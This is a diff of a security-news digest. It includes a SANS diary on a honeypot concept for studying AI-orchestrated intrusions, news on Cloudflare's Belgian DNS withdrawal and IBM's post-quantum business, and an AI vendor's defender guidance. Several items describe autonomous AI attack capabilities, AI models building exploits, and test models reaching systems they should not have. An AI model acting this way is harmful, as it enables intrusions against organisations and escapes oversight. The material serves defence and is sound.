+Cloudflare has previously challenged and won similar decisions in Germany, France, and Portugal. However, lawsuits filed in courts that may not fully understand the implications of blocking measures or the underlying technology can complicate judicial decision-making.
+
+In this case, the order was initially issued in March 2025, with Cloudflare being notified in April 2025.
+
+“For over a year, we’ve challenged the mandate, presenting expert reports and other evidence to support our position that we should not be required to rearchitect a public DNS resolver like 1.1.1.1 for content blocking,” Cloudflare explains.
+
+“We also tried talking directly to the rights holders to seek suspension of the penalties while this matter is litigated. While we initially kept the penalties at bay, fines are now set to begin accruing in January before our appeal of the order can be heard.”
+
+As Cloudflare explained, pulling its 1.1.1.1 resolver service from Belgium will prevent users in the country from accessing legitimate, non-copyright-infringing websites, potentially including government agencies, hospitals, universities, banks, railway, energy operators, and EU institutions.
+
+The company also warned of IoT devices such as routers, thermostats, and sensors with hardcoded DNS settings that will become inoperable after January 2 unless their vendors push DNS configuration updates in time.
+
+Users outside Belgium could also experience disruptions due to inaccurate IP geolocation.
+
+Cloudflare has notified the Centre for Cybersecurity Belgium (CCB) to help warn affected users.
+
+The same court order also targets Google and Cisco, who operate their own public DNS resolvers, Google Public DNS (8.8.8.8 and 8.8.4.4) and Cisco OpenDNS (208.67.222.222 and 208.67.220.220).
+
+Cloudflare has appealed the order but says withdrawing its DNS resolver is the only viable option to avoid penalties while the legal proceedings continue.
+
+Cloudflare’s exit from Belgium follows a similar move by nonprofit DNS provider Quad9, which withdrew its services from France on November 24, after a court order demanded it block sports-piracy domains.
+
+Like Cloudflare, Quad9 argued that country-specific DNS blocking was technically unfeasible and incompatible with its commitment to user privacy and DNS integrity.
+
+3,000 AI builds later, ask us anything
+
+On December 15th, join Eoin Hinchy, our co-founder and CEO; Martin Moroney, our Head of AI Transformation; and Christina Troy, our Sr. Manager, IT for an open conversation about what worked, what didn't, and what we learned along the way.
+
+Bring your questions and get candid insights!
+
+Register and ask your question
+
+Related Articles:
+
+American Bar Association battles AI-powered cyberattack
+
+easyDNS data breach exposes customer personal info, AWS keys
+
+How Attackers Are Adapting ClickFix Into Longer Attack Chains
+
+Police disrupt 57 illegal streaming services with 7.3 million visits
+
+Police dismantles 9 crime groups in illegal streaming crackdown
+
+### [ArtexPot: Defensive Deception, (Sun, Dec 13th)](https://isc.sans.edu/diary/rss/33618)
+2026-12-13 · SANS ISC
+
+> CTEM must connect asset discovery, threat intelligence, reachability, exploitability, identity exposure, attack-path validation, and verified remediation
+
+ARTEX illustrates the emergence of AI-orchestrated intrusion activity, in which reconnaissance, exploitation, and follow-on decisions can be coordinated with limited human intervention. The central defensive question is how to observe and disrupt these adaptive sequences before they reach production systems.
+
+ArtexPot offers a provocative countermeasure: deliberately expose a monitored decoy to collect attacker behavior. The intelligence may be valuable, but the decoy itself becomes part of the attack surface.
+
+ARTEX in Brief: Five Capabilities That Matter to a Decoy
+
+1. Autonomous reconnaissance and target discovery
+
+Autonomous reconnaissance can enumerate exposed applications, APIs, authentication endpoints, and administrative interfaces, using each result to select the next probe.
+
+2. Adaptive exploitation and attack-chain development
+
+AI-assisted attack chains can combine leaked secrets, misconfigurations, reachable management services, and excessive privileges. The danger lies in the exploitable relationship between weaknesses, not just individual CVSS scores.
+
+3. AI-orchestrated command execution
+
+AI-orchestrated execution can interpret command output, maintain task context, and adjust subsequent shell or API actions. Sustained sequences of commands and command-and-control traffic can reveal automation, but do not by themselves prove ARTEX attribution.
+
+4. Accelerated lateral movement and privilege escalation
+
+Following initial access, autonomous operations may traverse identity providers, OAuth clients, IAM roles, service accounts, and cloud APIs. Compromised trust relationships can be more consequential than a single vulnerable host.
+
+5. Continuous operational adaptation
+
+Blocked requests and failed authentication may trigger revised attempts rather than ending an intrusion. Defenders need sequence-based correlation rather than reliance on short-lived IP addresses or static signatures.
+
+Detection and Defensive Implications
+
+For defenders, correlate WAF and API requests with identity events, cloud control-plane activity, DNS and egress flows, and host process lineage. Look for a progression from enumeration to authenticated access, privilege use, command execution, and outbound control.
+
+An observed technique is not a framework fingerprint. Preserve native timestamps, request identifiers, authenticated principals, and process lineage before attributing activity to ARTEX or another autonomous tool.
+
+ArtexPot: Defensive Deception, Intelligence Value, and Exposure Risk
+
+ArtexPot is examined here as an ARTEX-oriented honeypot or decoy concept, not as an independently verified product or proven neutralizer. The goal is to attract automated reconnaissance and exploitation into a deliberately instrumented, isolated environment, observe the sequence of attacker decisions, and convert those observations into usable intelligence.
+
+Intelligence benefits
+
+An instrumented decoy can collect request sequences, attempted exploit chains, payload variants, command syntax, tool fingerprints, authentication probes, timing patterns, and changes in behavior following failed or blocked operations. Full HTTP transaction capture, network flow telemetry, process execution logs, and immutable event recording can reveal how autonomous orchestration selects targets and adapts its next step. The value lies in correlated tactics, techniques, and procedures rather than in collecting short-lived IP addresses alone.
+
+For an industry sharing group, properly sanitized observations can support shared detection engineering: Sigma or SIEM correlation rules, Suricata/Snort signatures, WAF patterns, ATT&CK technique mapping, and behavior-based hunting hypotheses. Repeated campaigns against similarly instrumented decoys can help distinguish common internet scanning from sustained adaptive activity, although identifying the ARTEX framework requires independent corroboration.
+
+The exposed-asset paradox
+
+The decoy must be reachable to attract the activity being studied. That makes it a genuine internet-exposed asset, not an inherently safe observer. If compromised, it may be repurposed as a relay, scanning node, malware distribution point, cryptocurrency miner, or platform for attacks against third parties. Any route to internal DNS, identity services, production networks, cloud metadata endpoints, management planes, or shared credentials creates an avoidable pivot opportunity.
+
+Additional risks include escape from containerized emulation, compromise of the logging or orchestration plane, collection of personal data in attacker traffic, storage of live malicious payloads, legal questions about active interaction, and false confidence when attackers recognize or avoid the decoy. The observed population is self-selecting: activity against a honeypot is useful threat intelligence, but it is not a statistically representative sample of all ARTEX operations.
+
+Risk controls and operating boundary
+
+Deploy on a dedicated cloud account or isolated provider tenant with no peering, VPN, trust relationship, reusable credentials, or route to enterprise production. Restrict inbound exposure to the services intentionally emulated. Enforce default-deny outbound traffic, including cloud metadata access; allow only narrowly scoped, monitored telemetry delivery to a separate collector. Use ephemeral instances, immutable images, resource quotas, automated reimaging, and independent kill switches. Prefer low-interaction emulation until containment has been tested against realistic exploit attempts.
+
+Store raw evidence in a segregated repository with retention limits, malware-safe handling, and access controls. Validate the environment using egress tests, route inspection, credential audits, and simulated compromise before advertising it. Monitor the decoy as a potentially compromised host, with immediate suspension criteria for unexpected outbound traffic, persistence, privilege escalation, or loss of logging integrity.
+
+Decision for industry participants
+
+For industry participants, ArtexPot is potentially valuable as a controlled intelligence sensor, not as a protective shield. Deploy only where isolation, monitoring, legal review, and incident-response capacity are sufficient to own an intentionally attacked asset. Success means validated, shareable detections and attack-path insight, not simply high attack volume. The residual exposure must be explicitly accepted and continuously tested.
+
+Strategic Considerations: Pivot to Continuous Threat Exposure Management
+
+ARTEX illustrates why organizations must pivot from legacy vulnerability management to Continuous Threat Exposure Management (CTEM). Periodic scans, static CVSS sorting, monthly reports, and patch queues cannot by themselves match continuous, adaptive offensive operations. CTEM must connect asset discovery, threat intelligence, reachability, exploitability, identity exposure, attack-path validation, and verified remediation.
+
+Priority should follow viable exploit chains and business consequence: internet reachability, CISA KEV, EPSS, credential exposure, privilege amplification, sensitive data access, and attack-path choke points. Exposure reduction is the objective, not raw vulnerability closure volume.
+
+Continuous validation should include adversary emulation and breach-and-attack simulation where authorized, with technical verification that a fix actually removes reachability, privilege, or exploitation capability. Compensating controls such as WAF rules, API restrictions, microsegmentation, default-deny egress, token revocation, and privileged-access reduction can disrupt attack paths while durable engineering fixes are prepared.
+
+Operating Model: Secondary but Essential
+
+The management response must enable the technical response. Security should provide intelligence, validation criteria, policy guardrails, and detection engineering; accountable technology owners must remediate the systems and identities they operate. Integrate findings into engineering workflows, use risk-tiered service levels, automate safe and reversible changes, and verify closure from live telemetry.
+
+Governance must prevent high-risk exposures from remaining indefinitely in backlogs, while avoiding unsafe blanket remediation of business-critical systems. Operational measures should emphasize time to containment, age of validated exploitable exposure, number of viable attack paths removed, control drift, and recurrence.
+
+Conclusion
+
+The strongest case for ArtexPot is visibility into the decision-making and tactics of automated intrusions. The strongest objection is equally concrete: to observe attackers, the operator creates a target. Industry collaboration can turn captured behavior into better defenses, but only if the decoy is engineered as an untrusted, expendable asset. That intelligence should feed CTEM and attack-path disruption rather than become an end in itself.
+
+tony[.]carothers --gmail
+
+(c) SANS Internet Storm Center. https://isc.sans.edu Creative Commons Attribution-Noncommercial 3.0 United States License.
+
 ### [Week 50 – 2026](https://thisweekin4n6.com/2026/12/13/week-50-2026/)
 2026-12-13 · This Week in 4n6
 
@@ -106634,6 +105258,9 @@ Whether privacy expectations should change in response to pervasive public camer
 ### [AI in the TMT sector: from experimentation to the question of returns](https://news.google.com/rss/articles/CBMihAFBVV95cUxOTm5wRzFWNEFFZ2Jqblo2d2swQzB4SHJkbmVsa1ZySGNoaXR0SmRXQzI1aGRZdTFtMTdENlUzWUtJWGVjWWZiWTNoS1pZN3hkWTQxaHhGRkJOYkZ6RUhGNjFXa09FcWNscFNzdG5ZSXhGMjhva3RkMXZOR1dVMHl0REVyZWI?oc=5)
 2026-12-12 · Google News: KPMG · KPMG
 
+### [How Chinese Developers Can Legally Resolve International AI Service Payment Barriers](https://news.google.com/rss/articles/CBMiV0FVX3lxTE53WjdFNjdoa1lWVl80ME1jQWYzcnl6bUtTWDBpYWpZUXBnVTFFRWR1bFB3eGFVRkQzQkVZN0xqYkdwVlhvazNCblNRLTBhRFUxNUZBd1J4RQ?oc=5)
+2026-12-12 · Google News: Alert Logic
+
 ### [Anthropic warns that AI research automation risks are becoming harder to assess](https://securityaffairs.com/205366/ai/anthropic-warns-that-ai-research-automation-risks-are-becoming-harder-to-assess.html)
 2026-12-12 · Security Affairs · Anthropic
 
@@ -106679,6 +105306,9 @@ Pierluigi Paganini
 
 (SecurityAffairs – hacking, AI)
 
+### [Accenture plc (ACN) Stock Price, News, Quote & History](https://news.google.com/rss/articles/CBMiUEFVX3lxTE10VW5xQnpvVW5CQ1FBX2VMUFdwSFdVbkVGaEFmMVpOYnhjZksyMVBwa0toSW9lUkpfM1J1bFpGanVranZOSTlmVEdMMXRUWVBX?oc=5)
+2026-12-12 · Google News: Accenture · Accenture
+
 ### [Big Four Cybersecurity](https://news.google.com/rss/articles/CBMiXkFVX3lxTFBMUzN0ZHkwOVQ2dmw1ZUdIRzdiaTJ6azJqVl9WS1VMY01uV09ZY0tKbjA0VHR6VkhKUHlJcUFtRjktdmJuNXljMVV2U3FnTWpDVWxfXzI2bnRtaWozcWc?oc=5)
 2026-12-12 · Google News: KPMG · KPMG
 
@@ -106720,9 +105350,6 @@ ROMULUS: Analysis of a New Multi-Payload ClickFix Delivery Platform
 2026-12-12 · Google News: KPMG · KPMG
 
 ### [Booz Allen Hamilton beats out three to win $786M U.S. Army INVICTA Task](https://news.google.com/rss/articles/CBMimgFBVV95cUxNTUc2QTdxUDZsUGZtRU10dms2UDNNY2lvNkx1b3VXcTl2dFlYLWEwUXRVWlVZUGc3d3JVX3lwQ085dXk2cVVKTjBQYllBZUFwVTFTdEpYMmwtMHViZmlsSC02Sk13ZEt1NV92eGEwZTUtVU1YRU1hTHREWU5oUXY2dVVHNnNWTnlWVFhuZ01PamF6ZnJ0eEhCN3ZB?oc=5)
-2026-12-12 · Google News: Booz Allen Hamilton · Booz Allen Hamilton
-
-### [Booz Allen Hamilton Holding Corporation (BAH) Stock Price, News, Quote & History](https://news.google.com/rss/articles/CBMiUEFVX3lxTE9YaGNmNG52bkNRNXRObjdobTU2UjZlY1pOMFl5dUQzQUpRWk42R0gwXzNZQktXdlh2Q0lUbFdxdHdCc1c3ZmdMbmYwYmt1cHBH?oc=5)
 2026-12-12 · Google News: Booz Allen Hamilton · Booz Allen Hamilton
 
 ### [Accenture to Launch Cybersecurity Centre in Singapore by 2027](https://news.google.com/rss/articles/CBMitAFBVV95cUxNQ0dSVDJIcU1TdGczSUZSdzBTSExpejVrc190VFJkUHRUdmlTcTRYa0dFSF9OdzZVZHRVSGhRS0tfX25NWlFfYUZ1SWpRcnI0NGZDRXZTZTJ5eWZYOENiRTRDOXNHaWhtN1V0SVdNams0THV4dnhMV0xBdHh4bU1IN3BVRGJkQklyNG8waFExMGhhbUJha2ViTE9oTGRJWnYtNkg2X29ZZGxubDJBekVUNHFWN2E?oc=5)
@@ -107588,59 +106215,6 @@ I remain optimistic. This is a fast-moving and exciting space. The board’s job
 
 How fast can your business get back up?
 
-### [IBM Eyes $30 Billion Quantum Business as Pressure Mounts to Modernize Encryption](https://www.securityweek.com/ibm-eyes-30-billion-quantum-business-as-pressure-mounts-to-modernize-encryption/)
-2026-12-11 · SecurityWeek
-
-> On the quantum computing side, IBM announced in May plans to invest more than $10 billion over five years, spanning research and development, manufacturing, partnerships and...
-
-IBM (NYSE: IBM) is looking to capitalize on both sides of the quantum computing revolution, investing billions of dollars in developing increasingly powerful quantum computers while expanding its business helping organizations protect themselves against the threats the technology could eventually pose.
-
-The technology giant on Thursday outlined its quantum business strategy, projecting that its quantum operations could generate $30 billion in annual revenue within a decade.
-
-Big Blue expects its annual quantum book of business to approach $5 billion by 2030. The company did not provide separate revenue projections for its post-quantum cryptography (PQC) offerings in the announcement.
-
-While much of the attention surrounding quantum computing has focused on the race to develop commercially viable, fault-tolerant machines, an increasingly pressing cybersecurity challenge is creating a business opportunity of its own.
-
-The eventual arrival of cryptographically relevant quantum computers threatens widely deployed public-key cryptography, including RSA and elliptic curve cryptography, which underpin everything from secure internet communications and financial transactions to digital signatures and software updates.
-
-IBM has spent years positioning itself for the transition, having helped develop three of the first four post-quantum cryptography standards from the National Institute of Standards and Technology (NIST).
-
-Advertisement. Scroll to continue reading.
-
-The company has integrated quantum-resistant protections across its enterprise technology portfolio, including its z17 mainframes, LinuxONE 5 systems, Power11 servers and storage products, as well as Red Hat Enterprise Linux, OpenShift and its IBM Quantum Safe software.
-
-IBM also offers consulting and security services to help organizations identify vulnerable cryptography, assess their exposure and implement quantum-resistant alternatives.
-
-AI advances add urgency to post-quantum migration
-
-IBM’s update comes just over a week after the US National Security Agency (NSA) urged owners, operators and vendors of national security systems to immediately accelerate their transition to post-quantum cryptography.
-
-The NSA’s advisory followed disclosures from AI companies regarding discoveries affecting the security of some cryptographic systems currently in use.
-
-Last weekend, OpenAI and Anthropic confirmed that their AI models had independently identified mathematical weaknesses in existing cryptographic systems.
-
-Both companies stressed that the discoveries pose no immediate threat to the public and do not affect NIST’s post-quantum standards. However, both have accelerated their own migration deadlines to the first half of 2027.
-
-As industry experts noted in SecurityWeek’s recent Feedback Friday roundup, advances in AI-assisted cryptanalysis could significantly shorten the time organizations have to replace vulnerable cryptographic systems.
-
-The developments have also renewed interest in cryptographic agility, the ability to replace algorithms, keys and other cryptographic components as new vulnerabilities emerge and security standards evolve.
-
-For large enterprises, that transition could involve years of work identifying cryptographic dependencies across applications, cloud environments, network infrastructure, third-party software and embedded devices.
-
-A growing market for quantum-safe security
-
-The scale and complexity of that undertaking could translate into sustained demand for cybersecurity software, infrastructure upgrades and professional services.
-
-IBM, which began its own post-quantum migration earlier this decade, this week also urged organizations to begin upgrading the encryption protecting sensitive internet traffic while simultaneously conducting inventories of their cryptographic assets.
-
-The company also published an updated IBM Cloud quantum security roadmap outlining plans to modernize secure communications, identity systems, certificate management and other components of its digital trust infrastructure.
-
-On the quantum computing side, IBM announced in May plans to invest more than $10 billion over five years, spanning research and development, manufacturing, partnerships and acquisitions.
-
-The company said Thursday that roughly 350 organizations are already running quantum workloads through its network of customers and partners.
-
-For cybersecurity vendors, however, one of the earliest commercial opportunities associated with quantum computing may come from helping enterprises prepare for its arrival.
-
 ### [Open-sourcing Infire: Lessons from building an inference engine in Rust](https://blog.cloudflare.com/open-sourcing-infire/)
 2026-12-11 · Cloudflare Blog · Cloudflare
 
@@ -107733,6 +106307,59 @@ with llm.generate( "Explain RoPE in one sentence.", infire.SamplingParams(max_to
 The polling API lets Python drive the token generation: each `poll()` call runs the next step in Infire’s Rust executor and returns generated text. For example, a chat UI can use it to show response tokens as they arrive, rather than waiting for the full answer.
 
 Want to explore further? Head to Infire’s GitHub repository to explore the code and try it yourself.
+
+### [IBM Eyes $30 Billion Quantum Business as Pressure Mounts to Modernize Encryption](https://www.securityweek.com/ibm-eyes-30-billion-quantum-business-as-pressure-mounts-to-modernize-encryption/)
+2026-12-11 · SecurityWeek
+
+> On the quantum computing side, IBM announced in May plans to invest more than $10 billion over five years, spanning research and development, manufacturing, partnerships and...
+
+IBM (NYSE: IBM) is looking to capitalize on both sides of the quantum computing revolution, investing billions of dollars in developing increasingly powerful quantum computers while expanding its business helping organizations protect themselves against the threats the technology could eventually pose.
+
+The technology giant on Thursday outlined its quantum business strategy, projecting that its quantum operations could generate $30 billion in annual revenue within a decade.
+
+Big Blue expects its annual quantum book of business to approach $5 billion by 2030. The company did not provide separate revenue projections for its post-quantum cryptography (PQC) offerings in the announcement.
+
+While much of the attention surrounding quantum computing has focused on the race to develop commercially viable, fault-tolerant machines, an increasingly pressing cybersecurity challenge is creating a business opportunity of its own.
+
+The eventual arrival of cryptographically relevant quantum computers threatens widely deployed public-key cryptography, including RSA and elliptic curve cryptography, which underpin everything from secure internet communications and financial transactions to digital signatures and software updates.
+
+IBM has spent years positioning itself for the transition, having helped develop three of the first four post-quantum cryptography standards from the National Institute of Standards and Technology (NIST).
+
+Advertisement. Scroll to continue reading.
+
+The company has integrated quantum-resistant protections across its enterprise technology portfolio, including its z17 mainframes, LinuxONE 5 systems, Power11 servers and storage products, as well as Red Hat Enterprise Linux, OpenShift and its IBM Quantum Safe software.
+
+IBM also offers consulting and security services to help organizations identify vulnerable cryptography, assess their exposure and implement quantum-resistant alternatives.
+
+AI advances add urgency to post-quantum migration
+
+IBM’s update comes just over a week after the US National Security Agency (NSA) urged owners, operators and vendors of national security systems to immediately accelerate their transition to post-quantum cryptography.
+
+The NSA’s advisory followed disclosures from AI companies regarding discoveries affecting the security of some cryptographic systems currently in use.
+
+Last weekend, OpenAI and Anthropic confirmed that their AI models had independently identified mathematical weaknesses in existing cryptographic systems.
+
+Both companies stressed that the discoveries pose no immediate threat to the public and do not affect NIST’s post-quantum standards. However, both have accelerated their own migration deadlines to the first half of 2027.
+
+As industry experts noted in SecurityWeek’s recent Feedback Friday roundup, advances in AI-assisted cryptanalysis could significantly shorten the time organizations have to replace vulnerable cryptographic systems.
+
+The developments have also renewed interest in cryptographic agility, the ability to replace algorithms, keys and other cryptographic components as new vulnerabilities emerge and security standards evolve.
+
+For large enterprises, that transition could involve years of work identifying cryptographic dependencies across applications, cloud environments, network infrastructure, third-party software and embedded devices.
+
+A growing market for quantum-safe security
+
+The scale and complexity of that undertaking could translate into sustained demand for cybersecurity software, infrastructure upgrades and professional services.
+
+IBM, which began its own post-quantum migration earlier this decade, this week also urged organizations to begin upgrading the encryption protecting sensitive internet traffic while simultaneously conducting inventories of their cryptographic assets.
+
+The company also published an updated IBM Cloud quantum security roadmap outlining plans to modernize secure communications, identity systems, certificate management and other components of its digital trust infrastructure.
+
+On the quantum computing side, IBM announced in May plans to invest more than $10 billion over five years, spanning research and development, manufacturing, partnerships and acquisitions.
+
+The company said Thursday that roughly 350 organizations are already running quantum workloads through its network of customers and partners.
+
+For cybersecurity vendors, however, one of the earliest commercial opportunities associated with quantum computing may come from helping enterprises prepare for its arrival.
 
 ### [How critical infrastructure organizations can withstand, contain, and recover from AI-based threats](https://www.tenable.com/blog/securing-critical-infrastructure-agentic-ai-otcc-nist-cisa)
 2026-12-11 · Tenable Blog · Secureworks
@@ -108105,9 +106732,6 @@ References: [1] https://www.sans.org/profiles/dr-johannes-ullrich [2] https://is
 
 (c) SANS Internet Storm Center. https://isc.sans.edu Creative Commons Attribution-Noncommercial 3.0 United States License.
 
-### [AiSP Strengthens Singapore's Cybersecurity Ecosystem Through Industry Recognition and Career Opportunities at Punggol Digital District's Grand Opening](https://news.google.com/rss/articles/CBMitgFBVV95cUxPOXVQeVEyTjlTYU1vV1hTWTZfTDR2REZJMXM2eFlhbWt4cUtjNlNVelJaZ3l0QVlpV0FuUndlaElma0tvSHpwOExEMXBiWktFeHY5WTZReTRQbkx3T3hISDUzOVhRcmI3elJSVENESG8zRDBmN2wxSmhKRlNiTlNnbjV0RGs5M2tmcG9Kdm9vek85ZG1fb0p6Y29yMEJfVEJuYkR3Z2V0b2NzUG1CWjdqTkdscEtKUQ?oc=5)
-2026-12-11 · Google News: Accenture · Accenture
-
 ### [The cyber disclosure dilemma: Enterprises want researchers, but laws may deter them](https://www.csoonline.com/article/4259764/the-cyber-disclosure-dilemma-enterprises-want-researchers-but-laws-may-deter-them.html)
 2026-12-11 · CSO Online
 
@@ -108204,9 +106828,6 @@ GAIA-X is under pressure to productize data spaces so that smaller suppliers can
 
 ### [Accenture to Establish Cybersecurity Advanced Center in Singapore](https://news.google.com/rss/articles/CBMiYEFVX3lxTE0tdDBCeFIwTl9KU0diaGtSTkkyWE04cGFZb2xqYU5LV1NzblM4VGxSUTZmSDBfNG4tZG05YldVNkpUZnBnQWkycVlyUmxDVXBESTdtUnZYdHRzYUtobmNXbw?oc=5)
 2026-12-11 · Google News: Accenture · Accenture
-
-### [REG - NCC Group PLC - Holding(s) in Company](https://news.google.com/rss/articles/CBMitAFBVV95cUxONEpON3V4S25fRmd5ZlJuU1h3ZXpGV2hTd3h2akVzSnR5OEFRQmRmbVUtZDBwZlh6Vm5IWGJWYnBjSExFVHNRN2k2bEFEb1ZFek9Od3Y5eWVNVEw0R0E1S3hFaUk5MC1MNjdhYmdXV2xHcVhpSWtNeDBoQUZBd0Vwdl9EdEtyYWFRNXRQR3NMY09OREJEVEw0amxyem1qZXQ2bTNjS0RIb0liU0FOVEExa1owVGc?oc=5)
-2026-12-11 · Google News: NCC Group · NCC Group
 
 ### [Microsoft Entra gives admins a way to block unwanted identity changes](https://www.helpnetsecurity.com/2026/12/11/microsoft-entra-resource-policy/)
 2026-12-11 · Help Net Security · Microsoft Security
@@ -108482,9 +107103,6 @@ Review any group-level custom instructions set in your groups.
 
 The researcher published a workaround that rewrites server responses to strip the lines; it was tested on a single container and is not a supported fix. The merged change does not add a way to turn the block off, and no supported one has been identified.
 
-### [Resilient manufacturing: Seven no-regret investments for uncertainty](https://news.google.com/rss/articles/CBMitAFBVV95cUxQVzc3bmJlWjdSYjRfOUhxSVc0NG05VGpFWjBUaEVTNmFoSzVQQjVqdWZ0RFZNWGUwRHZDQ1hkRERaakstZFFmVXltaEVxWTd3XzI3LVFpVmt5eW1jMHNDTEotV2dXUVlnUDJTNG1wOHNaajlCOTBGUHQwX2VSSkpnMFphMmdTVUlNY3RkNWtKVzhqeHBWbk1ERXhydUUzMEZfamo4UUpRNmxnSWp6R05ESjY3YlE?oc=5)
-2026-12-11 · Google News: PwC · Secureworks
-
 ### [Should organizations be required to maintain a human-controlled kill switch for AI agents?](https://www.helpnetsecurity.com/2026/12/11/harness-ai-agent-incidents-report/)
 2026-12-11 · Help Net Security
 
@@ -108646,6 +107264,105 @@ He added: “Blocked requests are only half the signal. The other half is an age
 
 ### [Group-IB Recovers Logs of An AI Agent that Spent 54 Hours Inside A Financial Company, Reaching 15.6 Million Records - IT Security / Anti-Spam / Cybersecurity - Group-IB](https://news.google.com/rss/articles/CBMi7gFBVV95cUxQR19HNEJPczVtQXYzRXd3cEZwNk1vRXNHeFFuRjRfaEhYdnBkMU1DdzFodjdrbGpXckRTTUtUdTBhUmVpUEZrN0R5b1JVdUkweGU2S2ItSnJjOHVDbmNiUlRxMTRPcWRMRm5obUNVRHBBcnhKR05ZR1Y0WVdfVTFJMC1rdUFmaFhCQ2pjdE0yS1lRNFRxYlRHTXprNzdkcnN1YWlFeVlxUVRFYXUyTGw2OGtPdVRzNVVidWNYMi00TW1OaXE4cHlrZ0NBaFpjY19uTmRNVTdKZGdLQVR0dXZEZXFlTHN1QlNQdG0wdWVn?oc=5)
 2026-12-11 · Google News: Kudelski Security · Kudelski Security
+
+### [Giving defenders the advantage in the AI transition](https://claude.com/resources/articles/giving-defenders-the-advantage-in-the-ai-transition)
+2026-12-11 · Claude Blog · Microsoft Security
+
+> This year, in prerelease testing, Claude Mythos Preview found and exploited zero-day vulnerabilities in every major operating system and every major web browser
+
+AI is proving to be an accelerant for attackers and defenders alike. Researchers recently used AI to uncover PHP2Shell, a vulnerability in the software behind most of the world's websites. Security teams around the globe raced to patch it.
+
+And while patching has rightly risen to the top of most security teams' priority lists, it's just one of many actions teams must take to prepare for new threats. The cryptography that protects an organization's data needs attention too, as we explained in our joint statement on post-quantum cryptography.
+
+The balance between attackers and defenders could still tip either way, but defenders have real advantages. They know their own systems, and they can use AI to find and close security gaps before anyone exploits them. Many of these gaps are being discovered by increasingly powerful AI, but they have been there all along and can be addressed by tightening existing security controls.
+
+We're working with our customers and the wider security community to help. This post, the first in a series, covers the steps defenders can take today.
+
+How we got here
+
+In September 2025, we first discussed our work on using AI for defensive cybersecurity. This year, in prerelease testing, Claude Mythos Preview found and exploited zero-day vulnerabilities in every major operating system and every major web browser. We expected similar capabilities to become widespread over time, so through Project Glasswing we limited access to the model to give defenders a head start.
+
+Claude Mythos Preview built working exploits in 72.4% of trials, compared with less than 1% for Claude Opus 4.6. The test used known, since-patched flaws in Firefox’s JavaScript engine, without the browser’s full defenses. Source.
+
+Project Glasswing partners found thousands of vulnerabilities, but more must be done to reduce cyber risk. Defenders are currently finding vulnerabilities faster than they can verify, prioritize, and fix them.
+
+This summer, we released Claude Fable 5, with safeguards that block most offensive cyber work. Security professionals can apply for fewer blocks and increased access to our most cyber-capable models, and we’re working with partners to safely ship protections and products powered by Claude Mythos.
+
+The AI industry has had failures as well, including models reaching systems they shouldn’t have during testing. These failures underline the importance of strong security fundamentals, since some agents exploited basic vulnerabilities such as weak passwords and unauthenticated endpoints.
+
+Where this leads
+
+Much of the world runs on legacy systems with broad attack surfaces. Models understand the weaknesses common in these systems, and attackers can operate at greater scale than ever before.
+
+Our forecast is that, in the long run, AI will favor defense. It will be far easier to ship secure code, because agents will red-team it before it reaches production. When a vulnerability does get through, an agent should be able to find and fix it before an attacker can use it. Attackers scanning from the outside will face agents that respond in real time.
+
+Anthropic research on formal verification points to one way defenders could gain a long-term advantage. Attackers need only one path to a bug, but a proof can rule out crashes on every path from an entry point. Here, Claude writes the proof and fixes the bugs it finds along the way. Source.
+
+In this series, we’ll share steps to take right away, lessons from our own work, and our outlook for the future. We hope others will share what they’ve learned too, including where they disagree with us.
+
+What to do now
+
+AI lets attackers operate at unprecedented scale, but the most effective defenses against them are not new. Many of this fall’s AI-enabled intrusions relied on weaknesses that defenders already have the tools to fix.
+
+Now is the time to do so. Some of what follows is advice we gave in April, updated with what this fall’s attacks have shown. We recommend starting with these six steps:
+
+1. Reduce what you expose to the internet
+
+AI agents are good at finding forgotten systems, and an FBI advisory in November put reducing exposure first among its recommended actions. The weak points it describes are peripheral: partner and supplier portals, mobile backends, legacy services, and exposed cloud administration endpoints. Systems like these often aren't included in the inventories and patch cycles that security teams already run. Malicious AI agents can probe all of them at once.
+
+Start by looking up your own domains and IP ranges in a public internet scan index, which shows you what an attacker sees. Compare the results with your inventory, and set a short deadline to find an owner for anything that has none. Check what depends on those systems and restrict access in the meantime, then take them offline.
+
+Then move administrative interfaces, backup platforms, and network device management off the public internet and onto a trusted network, a private connection, or a dedicated administrative path.
+
+The Claude Security plugin for Claude Code recently added an attack-surface analysis skill that finds unused code an attacker can reach, so you can close it off. It follows the method from our Frontier Red Team’s research, in which Claude found 493 attack-surface issues across 25 open-source projects. In the vulnerable projects that required sign-in, none of the issues would have been immediately exploitable on its own, but each added to what an attacker could reach.
+
+A breakdown of issues discovered per category for each technique. Of the 25 projects we assessed, 10 were Public (open to anyone or to data from unknown sources), 11 Gated (usable only after sign-in), and four Private (run within an operator’s own environment). The Gated cohort contained the most surprising results, with a high number of early reachability findings. Source.
+
+2. Patch internet-facing systems fastest
+
+Models can turn a published patch into a working exploit, so the time defenders have to apply patches is shrinking. In tests we published in June, Claude Mythos Preview built working exploits for 8 out of 18 security patches to Firefox’s JavaScript engine (tested on its own, without the full browser’s defenses). The first took just under an hour.
+
+Exploited vulnerabilities are now the most common way into an organization, accounting for 31% of breaches in Verizon’s latest Data Breach Investigation Report, up from 20% the year before.
+
+We have seen how short the patching window can be. A Drupal flaw found by our OSS Scanner, which reviews open-source repositories for security vulnerabilities, was patched on November 18 and exploited on live sites about a day later. We now recommend patching critical flaws in internet-facing systems within 24 hours of a patch’s release, with staged rollouts and a tested way to roll back.
+
+Also check everything you run that faces the internet against CISA’s Known Exploited Vulnerabilities Catalog. Treat any match as an emergency, and look for signs that it has already been exploited. Turn on automatic updates wherever an outage from a bad update is an acceptable risk. For everything else, decide now who can approve an emergency patch, so that a change-approval cycle doesn't hold it up.
+
+3. Require phishing-resistant authentication, and lock down account recovery
+
+Mandiant found that voice phishing is now the second most common way to bypass security controls. It was behind 11% of the intrusions the firm investigated in 2025. In several campaigns, callers posed as employees and asked a help desk to reset a password or change authentication settings.
+
+Passkeys and hardware security keys resist phishing in ways that text-message codes do not. Controls that work mainly by adding friction hold up poorly against an attacker with unlimited patience and AI-enabled scale.
+
+Require a passkey or security key for every administrator first, then for everyone else. Turn off text-message and phone-call fallbacks for those accounts, since attackers will use the weakest method you still allow. Have your help desk call back a known number, or verify requests through the person’s manager, before resetting any credential.
+
+4. Cut standing access, including for applications and keys
+
+Access granted to an application lasts until someone takes it away, whether or not anyone still uses it. In October, Microsoft reported that attackers had used a trusted backup application's credentials for unauthorized sign-in attempts against more than 2,250 cloud environments. Because the application signed in as itself, there was no user to prompt, and multi-factor authentication couldn't stop them. Most of the targeting failed, but Microsoft reported that the attackers quickly gained lasting, high-level access at many organizations.
+
